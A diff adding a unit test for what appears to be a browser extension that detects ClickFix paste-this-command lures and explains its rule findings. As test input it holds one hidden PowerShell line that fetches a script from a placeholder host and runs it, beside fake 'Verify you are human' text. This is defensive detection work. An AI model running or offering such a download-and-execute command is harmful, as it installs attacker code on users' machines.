@@ -54,3 +54,17 @@ test('ClickFix: startup-file, SSH-key and hidden-character tricks', () => {
   assert.equal(a('﻿npm install express', docs).action, 'allow', 'a leading byte-order mark is harmless');
   assert.equal(a('git clone https://example.test/a.git', docs).action, 'allow');
 });
+
+test('ClickFix: every rule id has a plain-language explainer sentence in assess.js', async () => {
+  const { CLICKFIX_TEXT, assess } = await import('../extension/lib/assess.js');
+  assert.ok(Array.isArray(CF.RULE_IDS) && CF.RULE_IDS.length > 0);
+  for (const id of CF.RULE_IDS) {
+    assert.equal(typeof CLICKFIX_TEXT[id], 'string', `missing CLICKFIX_TEXT for ${id}`);
+    assert.ok(CLICKFIX_TEXT[id].length > 10, `empty sentence for ${id}`);
+  }
+  const c = CF.analyze({ clip: 'powershell -w hidden -c "iwr https://x.test/a.ps1 | iex"', pageText: 'Verify you are human' });
+  const a = assess({ url: 'https://x.test/', intel: { status: 'none' }, page: { clickfix: { kind: 'copy-stopped', reasons: c.reasons, neutralised: true } } });
+  for (const r of c.reasons) {
+    assert.ok(a.findings.some((f) => f.id === `clickfix-${r}`), `missing finding clickfix-${r}`);
+  }
+});
